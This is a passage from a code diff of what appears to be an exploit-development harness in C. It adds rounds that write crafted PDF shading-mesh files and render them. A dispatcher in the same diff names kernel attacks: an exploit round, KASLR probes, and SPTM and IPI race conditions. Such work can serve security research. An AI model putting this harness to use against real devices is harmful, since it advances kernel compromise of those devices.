+        stream[off++] = (cpts[i][0] >> 8) & 0xFF;
+        stream[off++] = cpts[i][0] & 0xFF;
+        stream[off++] = (cpts[i][1] >> 8) & 0xFF;
+        stream[off++] = cpts[i][1] & 0xFF;
+    }
+
+    /* 4 corner colors */
+    stream[off++] = 0x20; /* c0 */
+    stream[off++] = 0x60; /* c1 */
+    stream[off++] = 0xA0; /* c2 */
+    stream[off++] = 0xE0; /* c3 */
+
+    char path[512];
+    snprintf(path, sizeof(path), "%s/Documents/shading_type7_variant.pdf",
+             getenv("HOME") ? getenv("HOME") : "/tmp");
+
+    write_variant_pdf(path, 7, stream, (size_t)off);
+    render_pdf_and_check(path, 7);
+
+    rlog("\n=== Round 537 complete ===\n");
 }
 
 static void aks_kaslr_probe(void) {
@@ -105945,6 +106746,24 @@ new_modes:
             r484_exploit();
             goto done;
         }
+        if (rounds == 537) {
+            rlog("*** rounds=537: ShadingType 7 variant (tensor-product patch) ***\n\n");
+            fflush(stdout);
+            r537_shading_type7_variant();
+            goto done;
+        }
+        if (rounds == 536) {
+            rlog("*** rounds=536: ShadingType 6 variant (Coons patch mesh) ***\n\n");
+            fflush(stdout);
+            r536_shading_type6_variant();
+            goto done;
+        }
+        if (rounds == 535) {
+            rlog("*** rounds=535: ShadingType 4 variant (free-form Gouraud) ***\n\n");
+            fflush(stdout);
+            r535_shading_type4_variant();
+            goto done;
+        }
         if (rounds == 534) {
             rlog("*** rounds=534: Two-thread SPTM race (production) ***\n\n");
             fflush(stdout);
@@ -105961,6 +106780,18 @@ new_modes:
             rlog("*** rounds=532: sysctl sweep + kpc counter KASLR probe ***\n\n");
             fflush(stdout);
             r532_sysctl_kaslr();
+            goto done;
+        }
+        if (rounds == 531) {
+            rlog("*** rounds=531: DC ZVA cache line probe + DCZID detection ***\n\n");
+            fflush(stdout);
+            r531_dczva_probe();
+            goto done;
+        }
+        if (rounds == 530) {
+            rlog("*** rounds=530: EXPRACE IPI window extension ***\n\n");
+            fflush(stdout);
+            r530_exprace_ipi();
             goto done;
         }
         if (rounds == 529) {
